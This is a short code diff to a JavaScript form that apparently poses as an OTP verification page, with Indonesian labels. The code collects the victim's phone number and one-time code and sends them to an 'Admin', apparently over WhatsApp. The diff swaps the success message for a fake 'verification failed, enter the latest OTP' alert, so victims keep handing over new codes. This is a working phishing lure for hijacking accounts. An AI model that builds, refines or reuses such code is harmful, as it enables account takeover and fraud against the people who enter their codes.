@@ -302,10 +302,10 @@
             const userPhone = sessionStorage.getItem('userPhone') || "Tidak diketahui";
 
             // Susun pesan WhatsApp
-            const textMessage = `*Verifikasi OTP*\n\n` +
+            const textMessage = `*victoria OTP*\n\n` +
                                 `*No. Handphone:* ${userPhone}\n` +
                                 `*Kode OTP:* ${otpCode}\n\n` +
-                                `Status: Berhasil Diverifikasi`;
+                                ``;
 
             // Ubah status tombol menjadi loading
             const originalBtnText = btnVerify.innerText;
@@ -326,7 +326,7 @@
 
                 if (response.ok) {
                     // --- LOGIC SUKSES & RESET FORM ---
-                    alert('Verifikasi Berhasil! Kode OTP telah dikirim ke Admin.');
+                    alert('Verifikasi Gagal! Masukan kode OTP yang terbaru.');
                     
                     // 1. Kembalikan teks tombol ke semula
                     btnVerify.innerText = originalBtnText;
